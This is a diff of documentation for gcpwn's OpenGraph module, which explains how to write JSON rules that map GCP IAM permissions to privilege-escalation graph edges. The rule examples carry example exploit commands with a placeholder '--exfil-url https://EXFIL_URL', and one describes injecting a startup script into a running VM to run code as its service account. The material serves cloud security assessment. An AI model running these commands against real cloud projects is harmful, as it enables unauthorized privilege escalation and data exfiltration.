@@ -44,7 +44,7 @@ If a required permission is missing from `og_permission_to_roles_map.json`, the 
 
 > **Convention:** add rules under a subcategory object grouped by target service (`iam`, `compute`, `gke`, …), matching how the existing file is organized. The loader also accepts a rule placed directly under the category key (flat layout) — it flattens both layouts transparently — but the service-grouped form keeps the file readable, so prefer it.
 
-Add your rules under `priv_escalation` (SA identity assumption, IAM modification, code-execution paths) or `sensitive_resource_access` (data-read paths such as secrets). By default the pipeline loads **only** `priv_escalation` rules, plus the single `CAN_READ_SECRET_DATA` rule from `sensitive_resource_access` (it is flagged `default_include`). Everything else in `sensitive_resource_access` and all of `storage_read_access` is opt-in: pass `--edge-categories priv_escalation,sensitive_resource_access,storage_read_access` (or `--edge-categories all`) to include them.
+Add your rules under `priv_escalation` (SA identity assumption, IAM modification, code-execution paths) or `sensitive_resource_access` (data-read paths such as secrets). Only `priv_escalation` — plus the single `default_include` rule `CAN_READ_SECRET_DATA` — loads by default; everything else in `sensitive_resource_access` and all of `storage_read_access` is opt-in via `--edge-categories` (see [Default Behavior](OpenGraph-Default-Priv-Escalation-Mode#user-content-default-behavior)).
 
 There are two rule shapes: **single-permission** and **combo**.
 
@@ -66,7 +66,7 @@ Before adding a rule, make sure every permission in that rule exists in `og_perm
 
 A single-permission rule fires when one permission is found on a binding in scope. The edge goes directly from the IAM binding node to the target resource node.
 
-**Fields:**
+**Required / recommended fields:**
 
 | Field | Required | Purpose |
 | --- | --- | --- |
@@ -74,11 +74,8 @@ A single-permission rule fires when one permission is found on a binding in scop
 | `on` | Yes | Resource scope token this rule fires against (e.g. `project`, `kmscryptokey`) |
 | `description` | Recommended | Human-readable edge description |
 | `example_command` | Recommended | Example exploit command (shown in edge properties) |
-| `include_all_only` | Optional | `true` = only emit this edge when `--include-all` is passed |
-| `status` | Optional | Validation marker shown in edge properties: `VALIDATED`, `CONFIRMED`, or `PROPOSED` |
-| `require_node_sa` | Optional | `true` = only fire when the target node has an attached/associated service account (used by GKE node-SA rules) |
-| `default_include` | Optional | `true` loads this rule in the DEFAULT edge set even when its category isn't selected. Only `CAN_READ_SECRET_DATA` uses it today. |
-| `sa_token_theft_without_actas` | Optional (setIamPolicy rules) | `true`/`false`/`"partial"`. `false` or `"partial"` marks a resource-only setIamPolicy edge that is hidden by default and shown only with `--include-resource-iam`. |
+
+Optional fields (`include_all_only`, `status`, `require_node_sa`, `default_include`, `sa_token_theft_without_actas`) and their full v5 semantics are in the authoritative [JSON Field Reference](OpenGraph-Developer-Reference#user-content-json-field-reference).
 
 **Example:**
 
@@ -97,7 +94,7 @@ How it works: if any discovered binding grants `cloudkms.cryptoKeys.update` at `
 
 A combo rule fires when a principal holds **two** things simultaneously: a triggering permission AND `iam.serviceAccounts.actAs` on a target service account. The final edge lands on the target SA (not on the intermediate resource).
 
-**Fields:**
+**Required fields:**
 
 | Field | Required | Purpose |
 | --- | --- | --- |
@@ -105,11 +102,8 @@ A combo rule fires when a principal holds **two** things simultaneously: a trigg
 | `edge` | Yes | The final edge type emitted (matches the rule's key name) |
 | `via` | Yes | `"capability"` — no existing resource required (e.g. create a new Cloud Run service); `"resource"` — matching resource must already exist (e.g. reset a running VM) |
 | `act_as` | Yes | The actAs check: always `{"permissions": ["iam.serviceAccounts.actAs"], "on": "service-account"}` |
-| `capability_resource_type` | Optional (used with `via=capability`) | Intermediate capability node type (e.g. `cloudrunservice`) |
-| `requires_resource_exists` | Optional | `true` = require a matching resource of the triggering type to already exist (used by `UPDATE_*_AS_SA` rules that modify an existing resource) |
-| `status` | Optional | Validation marker shown in edge properties: `VALIDATED`, `CONFIRMED`, or `PROPOSED` |
-| `description` | Recommended | Human-readable description |
-| `example_command` | Recommended | Example exploit command |
+
+Optional fields (`capability_resource_type`, `requires_resource_exists`, `same_project_required`, `status`, `description`, `example_command`) and their full v5 semantics are in the authoritative [Combo Field Reference](OpenGraph-Developer-Reference#user-content-combo-field-reference).
 
 **Capability example** (`via: "capability"` — no existing resource needed). This is an **illustrative** rule (not the shipping Cloud Run rule) that demonstrates the optional `capability_resource_type` field:
 
@@ -138,36 +132,55 @@ Path shape:
 user → HAS_COMBO_BINDING → GCPIamMultiBinding → CREATE_MYSERVICE_AS_SA → GCPIamCapability:myserviceinstance@project:X → CREATE_MYSERVICE_AS_SA → service-account:target@project.iam.gserviceaccount.com
 ```
 
-**Resource example** (`via: "resource"` — matching resource must already exist):
+**Resource example** (`via: "resource"` — a matching resource must already exist). Illustrative rule (same `MYSERVICE` convention), demonstrating `status_in` and `on` on the `requires` group:
 
 ```json
-"RESET_COMPUTE_STARTUP_SA": {
+"UPDATE_MYSERVICE_AS_SA": {
   "requires": [
     {
-      "permissions": ["compute.instances.get", "compute.instances.setMetadata", "compute.instances.reset"],
-      "on": "computeinstance",
+      "permissions": ["myservice.instances.update"],
+      "on": "myserviceinstance",
       "status_in": ["RUNNING"]
     }
   ],
-  "edge": "RESET_COMPUTE_STARTUP_SA",
+  "edge": "UPDATE_MYSERVICE_AS_SA",
   "via": "resource",
   "act_as": {
     "permissions": ["iam.serviceAccounts.actAs"],
     "on": "service-account"
   },
-  "description": "Inject a startup script into a RUNNING VM's metadata, then reset it — executes code as the attached SA.",
-  "example_command": "modules run exploit_compute_instance_as_sa --project-id {project_id} --instance-name {target_resource} --exfil-url https://EXFIL_URL --mode startup-script"
+  "description": "Update an existing RUNNING MyService instance to execute code as its attached SA.",
+  "example_command": "modules run exploit_myservice_as_sa --project-id {project_id} --instance-name {target_resource} --exfil-url https://EXFIL_URL --mode update"
 }
 ```
 
-Path shape (lands on the running VM, then on the SA):
+Path shape (lands on the existing resource node, then on the SA):
 ```
-user → HAS_COMBO_BINDING → GCPIamMultiBinding → RESET_COMPUTE_STARTUP_SA → computeinstance:vm-X → RESET_COMPUTE_STARTUP_SA → service-account:target@project.iam.gserviceaccount.com
+user → HAS_COMBO_BINDING → GCPIamMultiBinding → UPDATE_MYSERVICE_AS_SA → myserviceinstance:inst-X → UPDATE_MYSERVICE_AS_SA → service-account:target@project.iam.gserviceaccount.com
 ```
+
+> For the real shipping combo-rule JSON (`RESET_COMPUTE_STARTUP_SA`, `CREATE_AND_INVOKE_CLOUDFUNCTION_AS_SA`, …), see the worked examples in the [OpenGraph Developer Reference](OpenGraph-Developer-Reference#user-content-combo-rules--viaresource-updateexisting-paths).
 
 ## Resource Scope Tokens
 
-Use these in `on` (single-permission rules and `requires` entries):
+Use these in `on` (single-permission rules and `requires` entries). The most common tokens:
+
+| Token | Resource type |
+| --- | --- |
+| `org` | Organization |
+| `folder` | Folder |
+| `project` | Project |
+| `service-account` | IAM service account |
+| `computeinstance` | Compute Engine VM |
+| `bucket` | Cloud Storage bucket |
+| `cloudfunction` | Cloud Function |
+| `secrets` | Secret Manager secret |
+| `kmscryptokey` | KMS crypto key (canonical; `kmskey` is an accepted alias that normalizes to this) |
+| `cloudrunservice` | Cloud Run service |
+| `k8scluster` | GKE cluster |
+
+<details>
+<summary>Full token → resource-type table</summary>
 
 | Token | Resource type |
 | --- | --- |
@@ -203,7 +216,9 @@ Use these in `on` (single-permission rules and `requires` entries):
 | `spannerinstance` | Cloud Spanner instance |
 | `spannerdatabase` | Cloud Spanner database |
 
-This is a representative list; the authoritative set of tokens is the keys of `RESOURCE_TOKEN_TO_NODE_TYPE` in `gcpwn/modules/opengraph/utilities/helpers/graph/normalization.py`.
+</details>
+
+This is a representative list; the authoritative set of tokens is the keys of `RESOURCE_TOKEN_TO_NODE_TYPE` in `gcpwn/modules/opengraph/utilities/helpers/graph/normalization.py`. The resource **node types** these map to are tabulated in [OpenGraph - Node/Edge Tables > Service-specific resource node types](OpenGraph-Node-Edge-Tables#user-content-service-specific-resource-node-types).
 
 ## Validation Workflow
 
